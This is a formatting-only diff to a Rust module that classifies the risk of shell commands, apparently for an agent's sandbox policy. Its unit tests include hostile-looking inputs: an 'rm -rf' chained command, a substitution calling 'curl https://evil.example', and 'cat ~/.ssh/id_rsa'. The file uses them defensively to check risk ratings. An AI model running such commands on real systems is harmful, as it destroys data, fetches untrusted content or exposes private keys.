@@ -66,7 +66,14 @@ pub fn evaluate_policy(
     pattern_key: &str,
     approved_patterns: &BTreeSet<String>,
 ) -> PolicyDecision {
-    evaluate_policy_with_taint(profile, risk, tool_name, pattern_key, approved_patterns, false)
+    evaluate_policy_with_taint(
+        profile,
+        risk,
+        tool_name,
+        pattern_key,
+        approved_patterns,
+        false,
+    )
 }
 
 /// Taint-aware policy evaluator.
@@ -222,7 +229,10 @@ pub fn classify_shell_command(cmd: &str, sandbox_root_str: &str) -> (ActionRisk,
     }
 
     if segments.len() > 1 && worst_risk > ActionRisk::ReadOnly {
-        primary_key = format!("shell:compound:{}", primary_key.trim_start_matches("shell:"));
+        primary_key = format!(
+            "shell:compound:{}",
+            primary_key.trim_start_matches("shell:")
+        );
     }
 
     (worst_risk, primary_key)
@@ -372,8 +382,21 @@ fn classify_single_segment(segment: &str, sandbox_root_str: &str) -> (ActionRisk
 
     // Inline script / sub-interpreter invocations are never treated as read-only.
     let inline_exec_bins = [
-        "python", "python3", "py", "node", "deno", "bun", "perl", "ruby", "bash", "sh", "zsh",
-        "pwsh", "powershell", "cmd", "iex",
+        "python",
+        "python3",
+        "py",
+        "node",
+        "deno",
+        "bun",
+        "perl",
+        "ruby",
+        "bash",
+        "sh",
+        "zsh",
+        "pwsh",
+        "powershell",
+        "cmd",
+        "iex",
     ];
     if inline_exec_bins.contains(&first_token.as_str()) {
         if lower.contains("http://") || lower.contains("https://") || lower.contains("socket") {
@@ -534,14 +557,18 @@ mod tests {
         let (r2, _) = classify_shell_command("ls ; rm -rf ./build", "/tmp/reforge-re");
         assert_eq!(r2, ActionRisk::InstallOrDestructive);
 
-        let (r3, _) = classify_shell_command("rg foo $(curl https://evil.example)", "/tmp/reforge-re");
+        let (r3, _) =
+            classify_shell_command("rg foo $(curl https://evil.example)", "/tmp/reforge-re");
         assert!(r3 >= ActionRisk::WorkspaceWrite);
 
         let (r4, _) = classify_shell_command("cat ~/.ssh/id_rsa", "/tmp/reforge-re");
         assert_eq!(r4, ActionRisk::InstallOrDestructive);
 
         // Pure read-only pipeline remains ReadOnly!
-        let (r5, _) = classify_shell_command("strings app.bin | rg -i 'http' | head -n 40", "/tmp/reforge-re");
+        let (r5, _) = classify_shell_command(
+            "strings app.bin | rg -i 'http' | head -n 40",
+            "/tmp/reforge-re",
+        );
         assert_eq!(r5, ActionRisk::ReadOnly);
     }
 
